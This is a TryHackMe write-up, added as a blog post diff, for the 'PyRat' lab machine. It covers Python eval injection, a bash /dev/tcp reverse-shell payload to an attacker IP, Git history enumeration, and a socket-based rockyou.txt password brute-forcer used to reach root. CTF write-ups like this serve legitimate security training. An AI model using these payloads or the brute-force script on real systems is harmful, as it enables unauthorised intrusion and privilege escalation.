@@ -1,0 +1,349 @@
+
+---
+title: "PyRat — Python Eval to Root"
+description: "TryHackMe write-up covering Python eval abuse, command execution, Git history enumeration and privilege escalation."
+pubDate: 2026-12-22
+category: "Binary Exploitation"
+tags:
+  - TryHackMe
+  - Python
+  - Command Injection
+  - Privilege Escalation
+  - Linux
+  - Git
+author: "Kryptonite"
+draft: false
+ctfName: "TryHackMe"
+ctfYear: 2026
+challengeName: "PyRat"
+difficulty: "Medium"
+---
+
+import Figure from '../../components/Figure.astro';
+import pyratImage from '../../assets/images/writeups/pyrat.png';
+
+
+
+<Figure
+  src={pyratImage}
+  alt="PyRat machine on TryHackMe"
+  caption="Figure 1 — PyRat challenge environment."
+/>
+
+## Context
+
+PyRat is a TryHackMe machine exposing a Python service on port 8000 that evaluates Python expressions.
+
+The objective is to obtain the user flag (`think`) and then escalate privileges to retrieve the root flag.
+
+## 1. Service reconnaissance
+
+First, connect to the service:
+
+```bash title="Initial connection"
+nc $TARGET 8000
+```
+
+The service evaluates the submitted input.
+
+Testing a standard shell command:
+
+```bash
+ls
+```
+
+Returns:
+
+```text
+name 'ls' is not defined
+```
+
+This is not a shell. The service appears to evaluate Python expressions using `eval()`.
+
+The return value is not automatically displayed, so we need to use `print()`.
+
+Test:
+
+```python
+print(1 + 1)
+```
+
+Response:
+
+```text
+2
+```
+
+This confirms that the service executes Python expressions.
+
+## 2. Command execution
+
+We can use Python's `os` module to execute system commands:
+
+```python
+print(__import__('os').popen('id').read())
+```
+
+Response:
+
+```text
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+We have obtained command execution in the context of `www-data`.
+
+## 3. Reverse shell
+
+First, identify the attacker's VPN interface address:
+
+```bash title="Attacker machine"
+ip a show tun0
+```
+
+Start a listener:
+
+```bash
+rlwrap nc -lvnp 4444
+```
+
+Then submit the reverse shell payload, replacing the IP with the attacker's actual VPN address:
+
+```python
+print(__import__('os').popen('bash -c "bash -i >& /dev/tcp/192.168.130.110/4444 0>&1"').read())
+```
+
+A reverse shell is received with the privileges of `www-data`.
+
+## 4. Basic enumeration
+
+Start enumerating the system:
+
+```bash
+id
+pwd
+ls /home
+ls -la /var/mail
+cat /var/mail/think
+```
+
+The email belonging to `think` reveals that a RAT was installed and mentions a GitHub repository.
+
+This provides a lead: there may be a Git repository containing useful information on the machine.
+
+## 5. Discovering the Git repository
+
+Search for Git metadata directories:
+
+```bash
+find / -name ".git" -type d 2>/dev/null
+```
+
+Interesting result:
+
+```text
+/opt/dev/.git
+```
+
+The repository belongs to `think`.
+
+Git refuses to access it because of the dubious ownership protection.
+
+We can work around this in our temporary environment:
+
+```bash
+cd /tmp
+export HOME=/tmp
+
+git config --global --add safe.directory /opt/dev
+
+git --git-dir=/opt/dev/.git log --oneline --all
+git --git-dir=/opt/dev/.git log -p --all
+```
+
+The Git history reveals an old file named `pyrat.py.old`.
+
+Relevant code:
+
+```python title="pyrat.py.old"
+def switch_case(client_socket, data):
+    if data == 'some_endpoint':
+        get_this_enpoint(client_socket)
+    else:
+        uid = os.getuid()
+        if (uid == 0):
+            change_uid()
+        if data == 'shell':
+            shell(client_socket)
+        else:
+            exec_python(client_socket, data)
+```
+
+Two interesting observations:
+
+- A `some_endpoint` branch exists before the privilege drop.
+- A `shell` branch exists after the privilege drop.
+
+This suggests that the order of endpoint handling matters.
+
+## 6. Checking the active process
+
+Inspect the running processes:
+
+```bash
+ps aux | grep pyrat
+```
+
+Notable output:
+
+```text
+root       729  /bin/sh -c python3 /root/pyrat.py 2>/dev/null
+root       730  python3 /root/pyrat.py
+```
+
+The active service runs as root through `/root/pyrat.py`.
+
+The file itself is not readable by `think`, but its process runs with root privileges.
+
+Now test the old endpoint against the live service:
+
+```bash
+nc $TARGET 8000
+```
+
+Submit:
+
+```text
+some_endpoint
+```
+
+Response:
+
+```text
+name 'some_endpoint' is not defined
+```
+
+The backdoor branch has been removed from the active version.
+
+`some_endpoint` is therefore a dead end on this instance.
+
+## 7. Understanding the active logic
+
+The active service exposes several relevant behaviors:
+
+- `shell`: executes `/bin/sh` after `change_uid()`, resulting in a `www-data` shell.
+- `admin`: a hidden endpoint protected by a password, which provides access to the shell as root.
+- Any other input: evaluated as a Python expression after the privilege drop.
+
+The important distinction is between the historical code and the active implementation.
+
+The exploitation path therefore goes through `admin`, not the obsolete `some_endpoint` branch.
+
+## 8. Exploiting the admin endpoint
+
+Reconnect to the service:
+
+```bash
+nc $TARGET 8000
+```
+
+Submit:
+
+```text
+admin
+```
+
+The service responds:
+
+```text
+Password:
+```
+
+Test a candidate password, for example:
+
+```text
+abc123
+```
+
+On successful authentication:
+
+```text
+Welcome Admin!!! Type "shell" to begin
+```
+
+Then submit:
+
+```text
+shell
+```
+
+We obtain a root shell.
+
+## 9. Password fuzzing (if necessary)
+
+If the password is not trivial, it may be possible to automate testing from the target machine using `rockyou.txt`.
+
+Create `/tmp/fuzz.py`:
+
+```python title="fuzz.py"
+import socket
+
+host = "127.0.0.1"
+port = 8000
+
+with open("/usr/share/wordlists/rockyou.txt", "r", errors="ignore") as f:
+    for pwd in f:
+        pwd = pwd.strip()
+
+        try:
+            s = socket.socket()
+            s.settimeout(3)
+            s.connect((host, port))
+
+            s.sendall(b"admin\r\n")
+            s.recv(1024)
+
+            s.sendall((pwd + "\r\n").encode())
+            resp = s.recv(1024).decode(errors="ignore")
+
+            s.close()
+
+            if "Password:" not in resp:
+                print("[+] PASSWORD FOUND:", pwd)
+                print(resp)
+                break
+
+        except Exception:
+            pass
+```
+
+Execute:
+
+```bash
+python3 /tmp/fuzz.py
+```
+
+This is an optional approach if the password cannot be identified through other means.
+
+## 10. Retrieving the flags
+
+Once root access is obtained:
+
+```bash
+id
+cat /root/root.txt
+cat /home/think/user.txt
+```
+
+Both flags can now be retrieved.
+
+## 11. Key takeaways
+
+Several important lessons emerge from this machine:
+
+1. **Understand the execution context.** A Python `eval()` service is not necessarily a shell. Use `print()` to inspect returned values.
+2. **Inspect historical Git data.** Old commits and deleted files can reveal implementation details that are no longer visible in the active source.
+3. **Distinguish historical code from live behavior.** The obsolete `some_endpoint` branch is not exploitable on the active instance.
+4. **Understand privilege transitions.** The order in which endpoints are handled and privileges are dropped determines the available execution context.
+5. **Investigate hidden application functionality.** The `admin` endpoint provides the actual path to root access.
+
+The central lesson is that understanding the application's execution flow is more valuable than blindly testing commands.
